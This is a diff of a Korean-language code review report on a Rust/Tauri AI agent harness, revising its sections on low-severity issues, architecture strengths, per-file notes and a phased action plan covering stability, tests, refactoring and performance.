+---
+
+### MEDIUM-13: 렌더 스코프 상수 재생성
+
+**파일**: `src-ui/src/components/ChatWindow.jsx:195`
+
+`PERSON_PROMPTS` 객체가 `StarterPrompts` 내부에서 매 렌더마다 재생성.
 
 **제안**: 모듈 스코프로 이동.
 
 ---
 
-## 5. 경미한 이슈 (Low)
+## 6. 경미한 이슈 (Low)
 
-### LOW-01: has_any_api_key() 항상 true 반환
+### LOW-05: approval.rs "stanby" 오타 가능성
 
-**파일**: `src-tauri/src/commands/auth.rs` (85-88행)
+**파일**: `src/services/approval.rs:136, 485`
 
 ```rust
-fn has_any_api_key() -> bool { true }
+path: "/approval/stanby".to_string(),   // standby?
 ```
 
-**제안**: 함수 제거하고 필드 하드코딩하거나, 실제 검사 구현.
+백엔드 API 경로가 `stanby`이면 정상. 아니면 404.
 
 ---
 
-### LOW-02: Emoji 사용 — 터미널 호환성
+## 7. 아키텍처 강점
 
-**파일**: `src/guardrail.rs` (131행)
-
-Unicode 미지원 터미널에서 렌더링 깨짐 가능.
-
----
-
-### LOW-03: mode 파라미터 타입 안전성 없음
-
-`list_conversations`의 `mode` 파라미터("works" vs "direct")가 문자열로만 공유. 프론트엔드/백엔드 간 타입 안전성 없음.
-
-**제안**: enum 또는 상수 정의.
+- **Workspace 구조**: CLI crate를 Tauri가 `agent-harness = { path = ".." }`로 재사용
+- **TransportClient**: `Arc<str>` zero-copy, Bearer 자동 주입, 헤더 화이트리스트, bytes→JSON 직접 파싱
+- **계층 분리**: `services/`(순수 async) / `cli.rs`(선언적) / `main.rs`(얇은 디스패치)
+- **안전 모듈**: `safety.rs`(프로토콜 수준) + `guardrail.rs`(비즈니스 규칙) 계층적 분리
+- **보안**: DOMPurify, Path Traversal 방어, 서버 측 권한 검증 — 기본기 양호
+- **15개 테스트**: 서비스 계층 핵심 기능 wiremock 커버
 
 ---
 
-### LOW-04: Round-Robin 세션 배정 오버플로우
+## 8. 파일별 상세
 
-**파일**: `src-tauri/src/ai/monica.rs` (284-291행)
+### safety.rs — CLI 입력 안전 검사
+HTTP 메서드별 사용자 확인 정책. `SafetyPolicy::enforce()` — POST/PUT/DELETE는 `-y` 또는 대화형 모드 필요.
 
-`AtomicUsize::fetch_add`로 round-robin. 세션별 rate limit 관리 없음.
+### guardrail.rs — AI/결재 가드레일
+자기결재 방지, 결재선 우회 방지, 금액 기반 경고. 감사 로그 기록.
 
-**영향**: 특정 세션 rate limit 고갈 가능
-**제안**: 세션별 rate limit 카운터 추가.
-
----
-
-## 6. 테스트 커버리지 갭 상세
-
-| 모듈 | 테스트 파일 | 상태 |
-|------|-----------|------|
-| CLI 파싱 | test_cli.rs | ✅ |
-| 권한 체계 | test_permission.rs | ✅ |
-| 가드레일 | test_guardrail.rs | ✅ |
-| 안전 검사 | test_safety.rs | ✅ |
-| 포매터 | test_formatter.rs | ✅ |
-| 설정 관리 | test_config.rs | ✅ |
-| 결재 서비스 | test_approval.rs, test_approval_service.rs | ✅ |
-| 캘린더 서비스 | test_calendar_service.rs | ✅ |
-| 할일 서비스 | test_todo_service.rs | ✅ |
-| 사용자 서비스 | test_user_service.rs | ✅ |
-| 알림 서비스 | test_notification_service.rs | ✅ |
-| 계약 관리 | test_contract.rs | ✅ |
-| 인증 (Casdoor) | test_casdoor.rs | ✅ |
-| HTTP 전송 | test_transport.rs | ✅ |
-| **Monica 엔진** | — | **❌ 0%** |
-| **OpenAI 엔진** | — | **❌ 0%** |
-| **Claude 엔진** | — | **❌ 0%** |
-| **chat.rs (대화 루프)** | — | **❌ 0%** |
-| **context.rs (토큰 관리)** | — | **❌ ~30%** |
-| **프론트엔드 전체** | — | **❌ 0%** |
-
-**wiremock 한계**: SSE(Server-Sent Events) 스트리밍 응답 모킹 불가 → AI 엔진 테스트 구현 어려움.
-
----
-
-## 7. 아키텍처 강점 (긍정 평가)
-
-- **Workspace 구조**: CLI crate를 Tauri가 `agent-harness = { path = ".." }`로 재사용 — 깔끔한 의존성
-- **TransportClient 공유**: `Arc<str>` 기반 zero-copy cloning, Bearer 토큰 자동 주입
-- **계층 분리**: `services/`(순수 async), `cli.rs`(선언적 정의), `main.rs`(얇은 디스패치)
-- **안전 모듈**: `safety.rs`(안전 검사) + `guardrail.rs`(AI 가드레일) — 결재 워크플로우 보호
-- **헤더 허용 목록**: `TransportClient::with_header()`에서 허용된 헤더만 전달
-- **15개 테스트 파일**: 서비스 계층 핵심 기능 커버 (wiremock 기반)
-- **Tauri IPC**: 프론트엔드 상태 관리 라이브러리 없이 React hooks + Tauri IPC만으로 구현
-
----
-
-## 8. 파일별 상세 분석
-
-### safety.rs — AI 안전 검사
-**역할**: CLI 명령 실행 전 안전 검사 (guardrail.rs와 분리)
-**차이**: `guardrail.rs`는 AI 응답/결재에 대한 가드레일(고액 경고, 감사 로그), `safety.rs`는 CLI 입력 자체의 안전성 검증.
-
-### pathing.rs — 경로 관리
-**역할**: `~/.config/works/` 등 설정 디렉토리 경로 관리. XDG 표준 미사용.
+### pathing.rs — API URL 정규화
+`/api/v1/` 접두사 정규화. 상대경로 → 절대경로 변환.
 
 ### feed.rs — 알림 폴링
-**역할**: 60초 간격 알림 폴링. `tokio::time::interval` 사용.
-**이슈**: 폴링 간격 하드코딩(60초). 설정 불가.
+60초 간격 `tokio::time::interval`. spawn 격리로 panic 안전. 오류 무시(silent skip).
 
 ### engine.rs — AiEngine trait
-**역할**: `AiEngine` trait 정의 (`send_message`, `model_name`, `max_context_tokens`).
-**평가**: 깔끔한 trait 추상화.
+`send_message`, `model_name`, `max_context_tokens`. `as_any()` downcast. 깔끔한 추상화.
 
 ### types.rs — AI 메시지 타입
-**역할**: `Message`, `ToolCall`, `StreamChunk`, `AiResponse` 등 핵심 타입.
-**평가**: 구조 양호. `serde` derive로 직렬화.
+`Message`, `ToolCall`, `StreamChunk`, `AiResponse`. Serde derive. Role이 String (enum 가능).
 
-### ModelSelector.jsx — Monica 모델 선택 UI
-**역할**: KLIC AI 탭에서 14개 Monica 모델 선택.
+### ModelSelector.jsx — 모델 선택
+마운트 1회만 모델 목록 로드. 런타임 변경 미반영 (폴링 없음).
 
-### SettingsModal.jsx — 설정 모달
-**역할**: API 키 입력, 모델 선택, 프롬프트 설정.
+### SettingsModal.jsx — 설정
+API 키 입력 → IPC 저장. 평문 state. 키 저장 후 `setApiKey('')`.
 
 ---
 
 ## 9. 권장 액션 플랜
 
-### Phase 1 — 보안 (즉시)
-1. `App.jsx` XSS → DOMPurify 도입
-2. `files.rs` Path Traversal → 허용 디렉토리 검증
-3. `auth.rs` API 키 파일 권한 → 0600
-4. `management.rs` 권한 검사 추가
+### Phase 1 — 안정성 (즉시, 1-2일)
+1. `calendar.rs` unwrap → 입력 검증 + `ok_or_else` (사용자 입력 panic 방지)
+2. `approval.rs` `days_elapsed_from` → `chrono` 교체 (크로스 플랫폼)
+3. `guardrail.rs` shell `date` → `chrono::Local::now()` 교체
+4. `todo.rs:274`, `approval.rs:1852` unwrap → `ok_or_else`
 
 ### Phase 2 — 테스트 (2-3주)
-1. AI 엔진 통합 테스트 프레임워크 구축 (SSE 목 서버)
-2. `chat.rs` 모드별 시나리오 테스트
-3. 프론트엔드 유닛 테스트 도입
+1. AI 엔진 테스트 하네스 구축 (SSE 목 서버)
+2. chat.rs 모드별 시나리오 테스트
+3. Vitest + React Testing Library 프론트엔드 테스트 도입
+4. useChat 경쟁 조건 수정 + 테스트
 
-### Phase 3 — 성능/아키텍처 (1-2주)
-1. `estimate_tokens()` → tiktoken 통합
-2. clone() 최적화 (Cow/Arc)
-3. `cli.rs` 36KB 분할
-4. `ChatWindow.jsx` 45KB 분할
-5. CLI/Tauri 공통 API 레이어 통합
+### Phase 3 — 리팩토링 (2-3주)
+1. `approval.rs` 3파일 분할
+2. `cli.rs` 도메인별 분할
+3. `ChatWindow.jsx` 5파일 분할
+4. `create_client` 공통화
+5. `map_approval_command` 헬퍼 추출 (~500줄 축소)
+
+### Phase 4 — 성능 (1주)
+1. `estimate_tokens()` → tiktoken 도입
+2. SSE String 버퍼링 최적화
+3. `reqwest` blocking feature 제거
